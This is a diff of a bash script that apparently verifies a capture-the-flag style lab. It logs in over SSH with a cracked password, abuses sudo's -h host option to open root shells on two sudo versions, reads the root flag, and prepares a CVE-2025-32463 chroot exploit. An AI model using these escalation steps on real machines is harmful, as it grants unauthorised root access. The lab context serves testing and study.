@@ -43,26 +43,30 @@ if sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" '/usr/bin/sudo -n /u
     echo "Unexpected: sudo without a host override succeeded"
     exit 1
 fi
-set +e
-HOST_UID_OUTPUT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -h $HOSTNAME_CLUE -n /usr/bin/id -u" 2>&1)"
-HOST_UID_STATUS=$?
-set -e
-printf '%s\n' "sudo 1.9.13p3 host-command exit=$HOST_UID_STATUS output=$HOST_UID_OUTPUT"
-test "$HOST_UID_STATUS" = "0"
-HOST_UID="$(printf '%s\n' "$HOST_UID_OUTPUT" | tail -n 1)"
-test "$HOST_UID" = "0"
+sudo_login_shell() {
+    local sudo_bin="$1"
+    local command="$2"
+    printf '%s\n' "$command" "exit" |
+        timeout 10 sshpass -p "$CRACKED" ssh -tt "${SSH_OPTS[@]}" "ike@$TARGET" "$sudo_bin -h $HOSTNAME_CLUE -i" 2>/dev/null
+}
 
-set +e
-LOCAL_HOST_UID_OUTPUT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/local/bin/sudo -h $HOSTNAME_CLUE -n /usr/bin/id -u" 2>&1)"
-LOCAL_HOST_UID_STATUS=$?
-set -e
-printf '%s\n' "sudo 1.9.17 host-command exit=$LOCAL_HOST_UID_STATUS output=$LOCAL_HOST_UID_OUTPUT"
-test "$LOCAL_HOST_UID_STATUS" = "0"
-LOCAL_HOST_UID="$(printf '%s\n' "$LOCAL_HOST_UID_OUTPUT" | tail -n 1)"
-test "$LOCAL_HOST_UID" = "0"
+HOST_UID_OUTPUT="$(sudo_login_shell /usr/bin/sudo 'id -u')"
+if ! printf '%s\n' "$HOST_UID_OUTPUT" | tr -d '\r' | grep -Fxq '0'; then
+    echo "sudo 1.9.13p3 host-option login shell did not return UID 0"
+    exit 1
+fi
 
-HOST_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "/usr/bin/sudo -h $HOSTNAME_CLUE -n /bin/cat /root/root.txt" 2>/dev/null)"
-test "$HOST_ROOT" = "$EXPECTED_ROOT"
+LOCAL_HOST_UID_OUTPUT="$(sudo_login_shell /usr/local/bin/sudo 'id -u')"
+if ! printf '%s\n' "$LOCAL_HOST_UID_OUTPUT" | tr -d '\r' | grep -Fxq '0'; then
+    echo "sudo 1.9.17 host-option login shell did not return UID 0"
+    exit 1
+fi
+
+HOST_ROOT_OUTPUT="$(sudo_login_shell /usr/bin/sudo 'cat /root/root.txt')"
+if ! printf '%s\n' "$HOST_ROOT_OUTPUT" | tr -d '\r' | grep -Fxq "$EXPECTED_ROOT"; then
+    echo "sudo 1.9.13p3 host-option shell could not read the Root Flag"
+    exit 1
+fi
 
 echo "[7/7] Verify CVE-2025-32463 with sudo 1.9.17; 1.9.13p3 must remain unaffected"
 base64 -w0 /tests/chroot-exploit.sh > "$WORK/chroot-exploit.b64"
